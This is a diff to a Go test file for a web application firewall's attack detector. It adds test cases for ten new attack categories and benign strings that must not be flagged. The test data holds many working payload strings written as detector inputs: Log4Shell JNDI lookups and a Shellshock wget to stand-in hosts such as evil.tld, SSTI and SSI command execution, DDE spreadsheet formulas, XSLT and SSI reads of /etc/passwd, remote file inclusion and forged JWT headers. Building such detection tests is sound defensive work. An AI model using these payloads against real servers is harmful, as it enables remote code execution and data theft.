@@ -45,9 +45,10 @@ func TestSemanticDetectsAttacks(t *testing.T) {
 		{CategorySSTI, "body", `t={% import os %}{{os.popen('id')}}`},
 		{CategorySSTI, "body", `v=#set($x="")$x.getClass().forName("java.lang.Runtime")`},
 		// ---- 表达式注入 ----
-		{CategoryExpr, "query", `?j=${jndi:ldap://evil.com/a}`},
-		{CategoryExpr, "header", "User-Agent: ${jndi:ldap://attacker.tld/x}"},
-		{CategoryExpr, "header", "Referer: ${jndi:${lower:l}${lower:d}ap://x}"},
+		// ---- JNDI 注入（从 expr 拆出单列）----
+		{CategoryJNDI, "query", `?j=${jndi:ldap://evil.com/a}`},
+		{CategoryJNDI, "header", "User-Agent: ${jndi:ldap://attacker.tld/x}"},
+		{CategoryJNDI, "header", "Referer: ${jndi:${lower:l}${lower:d}ap://x}"},
 		{CategoryExpr, "body", `sp=#{T(java.lang.Runtime).getRuntime().exec('calc')}`},
 		{CategoryExpr, "query", `?o=%{@java.lang.Runtime@getRuntime().exec('id')}`},
 		{CategoryExpr, "body", `s2=#context['com.opensymphony.xwork2.dispatcher.HttpServletResponse']`},
@@ -343,6 +344,119 @@ func TestSemanticIgnoresBenignExtended(t *testing.T) {
 	}
 	for _, tc := range benign {
 		in := &Input{Method: "POST", Path: "/", Host: "shop.example.com"}
+		switch tc.where {
+		case "query":
+			in.Query = tc.text
+		case "body":
+			in.Body = tc.text
+		case "header":
+			in.Headers = tc.text
+		}
+		res := semEngine().Inspect(in)
+		if res.Score > 0 {
+			t.Errorf("误报: %s %q → %v", tc.where, tc.text, res.Hits)
+		}
+	}
+}
+
+// —— v1.7 第三批扩类测试（10 类：XSLT/SSI/CSV/JNDI/JWT/Shellshock/类加载/RFI/XQuery/HTTPoxy）——
+
+func TestSemanticDetectsThirdBatch(t *testing.T) {
+	cases := []struct {
+		cat   string
+		where string
+		text  string
+	}{
+		// ---- XSLT 注入 ----
+		{CategoryXSLT, "body", `<xsl:value-of select="document('file:///etc/passwd')"/>`},
+		{CategoryXSLT, "body", `<xsl:stylesheet xmlns:xsl="http://www.w3.org/1999/xsl/transform" version="1.0">`},
+		{CategoryXSLT, "query", `?x=document('http://evil.tld/x.xml')`},
+		{CategoryXSLT, "body", `<xsl:template match="/"><xsl:copy-of select="document('file:///etc/hosts')"/></xsl:template>`},
+		// ---- SSI 注入（原文匹配）----
+		{CategorySSI, "body", `<!--#exec cmd="id"-->`},
+		{CategorySSI, "body", `<!--#include virtual="/etc/passwd"-->`},
+		{CategorySSI, "query", `?x=<!--#echo var="DATE_LOCAL"-->`},
+		// ---- CSV / 公式注入 ----
+		{CategoryCSVI, "body", `name=1,=cmd|' /C calc'!A0`},
+		{CategoryCSVI, "query", `?v==cmd|' /C notepad'!A0`},
+		{CategoryCSVI, "body", `x=+msexcel|' /C calc'!A0`},
+		{CategoryCSVI, "body", `a=@dde|' /c calc'!a0`},
+		// ---- JNDI 注入 ----
+		{CategoryJNDI, "query", `?u=${jndi:ldap://evil.tld/a}`},
+		{CategoryJNDI, "header", "User-Agent: ${jndi:rmi://evil.tld/a}"},
+		{CategoryJNDI, "body", `x=${${lower:j}ndi:ldap://evil.tld/a}`},
+		{CategoryJNDI, "query", `?x=${jndi:${env:FOO}://evil}`},
+		// ---- JWT 攻击 ----
+		{CategoryJWT, "body", `{"alg":"none","typ":"JWT"}`},
+		{CategoryJWT, "query", `?token=eyJhbGciOiJub25lIn0.eyJzdWIiOiIxIn0.abc`},
+		{CategoryJWT, "body", `{"kid":"../../../../etc/passwd","alg":"RS256"}`},
+		{CategoryJWT, "body", `{"jku":"https://evil.tld/jwks.json","alg":"RS256"}`},
+		// ---- Shellshock ----
+		{CategoryShellshk, "header", `User-Agent: () { :;}; /bin/bash -c "id"`},
+		{CategoryShellshk, "body", `x=() { :;}; echo vulnerable`},
+		{CategoryShellshk, "query", `?q=() { :;}; wget http://evil.tld/x`},
+		// ---- Spring 类加载操纵 ----
+		{CategoryClassload, "body", `class.module.classLoader.resources.context.parent.pipeline.first.pattern=x`},
+		{CategoryClassload, "query", `?c=class.classLoader.urls[0]`},
+		{CategoryClassload, "body", `x=getClass().getClassLoader()`},
+		// ---- 远程文件包含 ----
+		{CategoryRFI, "query", `?page=https://evil.tld/shell.txt`},
+		{CategoryRFI, "body", `file=http://evil.tld/x.php`},
+		{CategoryRFI, "body", `include('https://evil.tld/x.php')`},
+		// ---- XQuery 注入 ----
+		{CategoryXQuery, "body", `for $x in doc('users.xml') return $x`},
+		{CategoryXQuery, "body", `let $q := collection('users')`},
+		{CategoryXQuery, "query", `?q=doc('x')`},
+		{CategoryXQuery, "body", `declare namespace local="http://x"`},
+		// ---- HTTPoxy ----
+		{CategoryHttpoxy, "header", "Proxy: http://evil.tld:8080"},
+		{CategoryHttpoxy, "header", "Host: demo.example.com\nProxy: http://evil.tld:8080"},
+	}
+	for _, tc := range cases {
+		in := &Input{Method: "POST", Path: "/", Host: "demo.example.com"}
+		switch tc.where {
+		case "query":
+			in.Query = tc.text
+		case "body":
+			in.Body = tc.text
+		case "header":
+			in.Headers = tc.text
+		}
+		res := semEngine().Inspect(in)
+		if !hasCat(res, tc.cat) {
+			t.Errorf("未检出 %s 于 %s: %q（hits=%v score=%d）", tc.cat, tc.where, tc.text, res.RuleIDs, res.Score)
+		}
+		if res.Action == "block" {
+			t.Errorf("单类命中不应 block: %s (%q) score=%d", tc.cat, tc.text, res.Score)
+		}
+	}
+}
+
+func TestSemanticIgnoresBenignThirdBatch(t *testing.T) {
+	benign := []struct {
+		where string
+		text  string
+	}{
+		// 表格公式（非 DDE/危险函数）
+		{"body", `total=SUM(A1:A5)&avg=AVERAGE(B1:B5)`},
+		{"body", `price=+12.5&delta=-3`},
+		// 正常 XSLT 讨论文本（无命名空间/危险函数）
+		{"body", `the xslt template maps xml nodes to html tables`},
+		// 正常 JWT（无 none/kid 注入/jku）
+		{"body", `{"alg":"RS256","typ":"JWT","kid":"key-2024-01"}`},
+		// 正常代理头（Proxy-Connection / Proxy-Authorization 不是 httpoxy）
+		{"header", "Proxy-Connection: keep-alive\nProxy-Authorization: Basic dXNlcjpwYXNz"},
+		// 普通 XML 文档（非 xsl 命名空间）
+		{"body", `<root><item id="1">hello</item></root>`},
+		// 普通 JS（let $x = 不是 XQuery）
+		{"body", `let $el = document.getElementById("x");`},
+		// 普通 Bash 讨论（无函数定义头）
+		{"body", `function deploy() { echo hi; }`},
+		// 普通文件参数（站内相对路径）
+		{"query", `?page=/docs/install&lang=zh`},
+	}
+	for _, tc := range benign {
+		in := &Input{Method: "POST", Path: "/", Host: "demo.example.com"}
 		switch tc.where {
 		case "query":
 			in.Query = tc.text
